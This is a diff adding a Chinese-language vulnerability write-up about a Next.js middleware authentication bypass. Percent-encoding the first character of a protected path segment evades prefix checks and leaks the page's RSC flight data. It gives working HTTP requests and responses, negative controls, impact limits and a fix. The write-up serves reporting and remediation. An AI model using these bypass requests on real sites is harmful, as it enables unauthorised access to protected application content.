@@ -1,0 +1,105 @@
+# Next.js middleware 百分号编码路径绕过（页面级鉴权绕过 → RSC flight 信息泄露）
+
+## 原理
+Next.js App Router 的 middleware 在 `NextRequest.nextUrl.pathname` 上拿到的是「未解码」的原始路径，
+而 middleware 若用 `pathname.startsWith('/zh-hk/agent')` 之类的字面量前缀判登录，就会漏掉
+`/zh-hk/%61gent`（解码后仍是 `/zh-hk/agent`）。middleware 放行后，框架内部 rewrite 用的却是
+解码后的路径，于是请求仍然命中受保护页面，返回其 RSC flight 载荷。
+
+关键证据是响应头同时出现：
+- `x-pathname: /%61gent`            ← 鉴权判定用的未解码路径
+- `x-middleware-rewrite: /zh-hk/agent`
+- `x-nextjs-rewritten-path: /zh-hk/agent`  ← 实际渲染用的解码路径
+
+## 复现（匿名，无需任何凭据）
+
+### 0. 认栈
+响应头含 `x-nextjs-*` / `x-middleware-rewrite`，前端 chunk 含 `self.__next_f.push`，即 Next.js App Router。
+本例版本 Next.js 15.5.7。
+
+### 1. 基线：受保护路径被 middleware 拦截
+```http
+GET /zh-hk/agent HTTP/2
+Host: <HOST>
+RSC: 1
+Accept: text/x-component
+User-Agent: <现代 Chrome UA>
+```
+预期：
+```
+HTTP/2 307
+Location: /zh-hk/login?redirect=http%3A%2F%2F<host>%2Fzh-hk%2Fagent
+content-type: text/plain
+```
+
+### 2. 绕过：段首字符百分号编码
+```http
+GET /zh-hk/%61gent HTTP/2
+Host: <HOST>
+RSC: 1
+Accept: text/x-component
+User-Agent: <现代 Chrome UA>
+```
+命中：
+```
+HTTP/2 200
+content-type: text/x-component
+content-length: <很大，本例 4,281,775>
+x-pathname: /%61gent
+x-locale: zh-hk
+x-middleware-rewrite: /zh-hk/agent
+x-nextjs-rewritten-path: /zh-hk/agent
+（无 Location）
+```
+flight body 片段（受保护页组件树 + 后台菜单 + i18n）：
+```json
+["",{"children":[["locale","zh-hk","d"],
+  {"children":["agent",{"children":["__PAGE__",{}]}]}]}]
+...
+{"name":"代理管理","path":"/zh-hk/agent",...}
+...
+"pathname":"/%61gent"
+```
+注意：页面内嵌 `NEXT_REDIRECT;replace;/;307` —— 应用层（React 组件）自身还有第二道 redirect，
+所以浏览器最终会跳登录，但 RSC payload 已在首包完整下发，取证必须看 body/响应头而非浏览器最终 URL。
+
+### 3. 阴性对照（必须做）
+```
+GET /zh-hk/%61gentx?_rsc=1qfbc   → 200 text/x-component，router state [["not_found","agentx","c"]]，
+                                   body 内「代理管理」出现 0 次
+GET /zh-hk/%61gent/zzz           → 同上 not_found
+```
+App Router 对不存在路由同样回 200 flight，所以「200」本身不是判据，必须验证解码后精确命中受保护段且
+出现该页独有内容。
+
+### 4. 影响边界（页面级，不是数据面）
+对业务数据接口再做无 token 请求（含编码变体）：
+```http
+GET /agent/agent_data/homepage HTTP/2
+Host: <HOST>
+x-Requested-With: XMLHttpRequest
+x-language: zh-hk
+x-platform: web
+x-utc: 480
+x-timeZone: Asia/Shanghai
+x-zkdex-env: 0
+（不带 x-au-token / x-token）
+```
+```
+HTTP/2 401
+{"msg":"Authentication failed. Please log in again.","code":400}
+```
+`/agent/agent_manage/user_list`、`/agent/agent_data/query_agent_config` 以及
+`/agent/%61gent_manage/user_list`、`/agent/agent%5Fmanage/user_list`、`/agent/./agent_manage/user_list`、
+尾斜杠变体全部 401（对照公开的 `/copy-trade/trader/detail` 200）。
+→ 绕过只到页面渲染层：泄露的是受保护页面的组件树 / 后台菜单 / 全量 i18n（信息泄露与暴露面测绘），
+不构成业务或资金数据读取。
+
+## 变体清单里哪些无效（本例实测）
+`/zh-hk/agent`（字面量）、尾斜杠、双斜杠、`/./`、`/agent%2F`、大小写、
+`next-router-prefetch`/`segment-prefetch` 共用等 13 类变体均 307；只有「受保护段首字符写 `%XX`」生效。
+注意 `%61` 是 `a`，要绕的段首字母是什么就编码什么；也可整段逐字编码。
+
+## 修复建议（供报告引用）
+middleware 应基于 `decodeURIComponent(pathname)` 或规范化后的路径做判定，并对多重编码做归一，
+不要对 `nextUrl.pathname` 原文做前缀匹配。
